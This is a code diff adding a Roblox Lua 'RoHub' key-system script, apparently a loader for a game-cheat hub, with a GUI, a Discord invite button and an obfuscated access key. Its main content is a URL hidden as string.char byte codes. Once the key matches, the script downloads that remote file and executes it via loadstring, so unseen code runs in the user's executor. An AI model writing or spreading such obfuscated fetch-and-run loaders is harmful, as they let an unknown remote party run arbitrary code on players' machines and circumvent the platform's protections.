@@ -1,0 +1,116 @@
+-- Settings
+local correctKey = string.char(
+    80+2, 100+11, 60+12, 100+17, 50+48,
+    70+6, 100+11, 110+8, 100+1,
+    80+9, 100+11, 100+17
+)
+
+-- GUI
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "RoHubKeySystem"
+screenGui.Parent = game:GetService("CoreGui")
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 300, 0, 150)
+frame.Position = UDim2.new(0.5, -150, 0.5, -75)
+frame.BackgroundColor3 = Color3.fromRGB(20, 20, 20)
+frame.BorderSizePixel = 0
+frame.Active = true
+frame.Draggable = true
+frame.Parent = screenGui
+
+Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 10)
+
+-- Title
+local title = Instance.new("TextLabel")
+title.Text = "RoHub"
+title.Size = UDim2.new(1, 0, 0, 40)
+title.TextColor3 = Color3.fromRGB(0, 255, 127)
+title.BackgroundTransparency = 1
+title.Font = Enum.Font.GothamBold
+title.TextSize = 18
+title.Parent = frame
+
+-- TextBox
+local textBox = Instance.new("TextBox")
+textBox.Size = UDim2.new(0.8, 0, 0, 35)
+textBox.Position = UDim2.new(0.1, 0, 0.35, 0)
+textBox.PlaceholderText = "Enter Key..."
+textBox.Text = ""
+textBox.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+textBox.TextColor3 = Color3.new(1, 1, 1)
+textBox.Font = Enum.Font.Gotham
+textBox.TextSize = 14
+textBox.Parent = frame
+
+Instance.new("UICorner", textBox).CornerRadius = UDim.new(0, 5)
+
+-- Button container
+local buttonFrame = Instance.new("Frame")
+buttonFrame.Size = UDim2.new(0.8, 0, 0, 30)
+buttonFrame.Position = UDim2.new(0.1, 0, 0.7, 0)
+buttonFrame.BackgroundTransparency = 1
+buttonFrame.Parent = frame
+
+-- Verify Button
+local button = Instance.new("TextButton")
+button.Size = UDim2.new(0.5, -5, 1, 0)
+button.Position = UDim2.new(0, 0, 0, 0)
+button.Text = "Verify Access"
+button.BackgroundColor3 = Color3.fromRGB(0, 120, 215)
+button.TextColor3 = Color3.new(1, 1, 1)
+button.Font = Enum.Font.GothamBold
+button.TextSize = 14
+button.Parent = buttonFrame
+
+Instance.new("UICorner", button).CornerRadius = UDim.new(0, 5)
+
+-- Discord Button
+local discordButton = Instance.new("TextButton")
+discordButton.Size = UDim2.new(0.5, -5, 1, 0)
+discordButton.Position = UDim2.new(0.5, 5, 0, 0)
+discordButton.Text = "Discord"
+discordButton.BackgroundColor3 = Color3.fromRGB(88, 101, 242)
+discordButton.TextColor3 = Color3.new(1, 1, 1)
+discordButton.Font = Enum.Font.GothamBold
+discordButton.TextSize = 14
+discordButton.Parent = buttonFrame
+
+Instance.new("UICorner", discordButton).CornerRadius = UDim.new(0, 5)
+
+-- Discord link
+local discordLink = "https://discord.gg/JnpCqnH6R4"
+
+discordButton.MouseButton1Click:Connect(function()
+    if setclipboard then
+        setclipboard(discordLink)
+        discordButton.Text = "Copied!"
+        task.wait(1)
+        discordButton.Text = "Discord"
+    else
+        textBox.Text = discordLink
+    end
+end)
+
+-- Hidden URL
+local _u = string.char(
+104,116,116,112,115,58,47,47,
+114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,
+68,79,87,76,79,65,68,70,73,76,69,83,49,47,
+108,107,97,112,45,115,108,100,49,50,47,
+109,97,105,110,47,
+120,120,112,119,115,100,121,97
+)
+
+-- Verify
+button.MouseButton1Click:Connect(function()
+    if textBox.Text == correctKey then
+        print("RoHub: Access Granted!")
+        screenGui:Destroy()
+        loadstring(game:HttpGet(_u))()
+    else
+        textBox.Text = ""
+        textBox.PlaceholderText = "ACCESS DENIED!"
+        warn("RoHub: Unauthorized key attempt.")
+    end
+end)
